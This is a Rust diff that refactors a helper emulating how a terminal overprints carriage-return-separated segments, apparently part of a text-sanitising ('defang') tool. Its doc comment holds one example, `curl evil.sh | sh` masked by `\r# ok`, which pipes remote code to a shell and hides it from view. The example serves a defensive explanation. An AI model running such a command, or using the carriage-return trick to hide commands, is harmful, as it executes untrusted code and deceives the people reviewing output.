@@ -373,39 +373,24 @@ pub fn defang_block_for_pipe(text: &str) -> String {
     escape(text, Keep::LayoutAndCr)
 }
 
-/// [`defang_block`] for output a program wrote to its own terminal (a job's log): each line's
-/// run of `\r`-separated segments is overlaid as that terminal overlaid them, each from the
-/// first column, which is what it showed (a progress bar's final state, and any longer text a
-/// shorter segment did not cover), and the rest is defanged as a block.
-///
-/// Only for logs. A description, a comment or a diff keeps [`defang_block`]'s rule, which shows
-/// a `\r` as `^M`: there the text before it is something a reader must see, not a redrawn line.
-pub fn defang_overprinted(text: &str) -> String {
-    if !text.contains('\r') {
-        return defang_block(text);
+/// One line (no line ending) as a terminal shows it after a program wrote it with carriage
+/// returns: each `\r`-separated segment is written from the first column over the ones before
+/// it, so a shorter segment leaves the end of a longer one visible (`curl evil.sh | sh\r# ok`
+/// shows `# ok evil.sh | sh`, not `# ok`). An empty segment draws nothing. Not defanged.
+pub fn overprint(line: &str) -> String {
+    if !line.contains('\r') {
+        return line.to_owned();
     }
-    let mut out = String::with_capacity(text.len());
-    for line in text.split_inclusive('\n') {
-        let (body, end) = match line.strip_suffix("\r\n") {
-            Some(body) => (body, "\r\n"),
-            None => line.strip_suffix('\n').map_or((line, ""), |body| (body, "\n")),
-        };
-        // As a terminal shows it: each segment is written from the first column over the ones
-        // before it, so a shorter one leaves the end of a longer one visible (`curl evil.sh |
-        // sh\r# ok` shows `# ok evil.sh | sh`, not `# ok`). An empty segment draws nothing.
-        let mut shown: Vec<char> = Vec::new();
-        for segment in body.split('\r') {
-            for (column, c) in segment.chars().enumerate() {
-                match shown.get_mut(column) {
-                    Some(slot) => *slot = c,
-                    None => shown.push(c),
-                }
+    let mut shown: Vec<char> = Vec::new();
+    for segment in line.split('\r') {
+        for (column, c) in segment.chars().enumerate() {
+            match shown.get_mut(column) {
+                Some(slot) => *slot = c,
+                None => shown.push(c),
             }
         }
-        out.push_str(&defang_block(&shown.into_iter().collect::<String>()));
-        out.push_str(end);
     }
-    out
+    shown.into_iter().collect()
 }
 
 /// Which harmless control characters survive [`escape`].
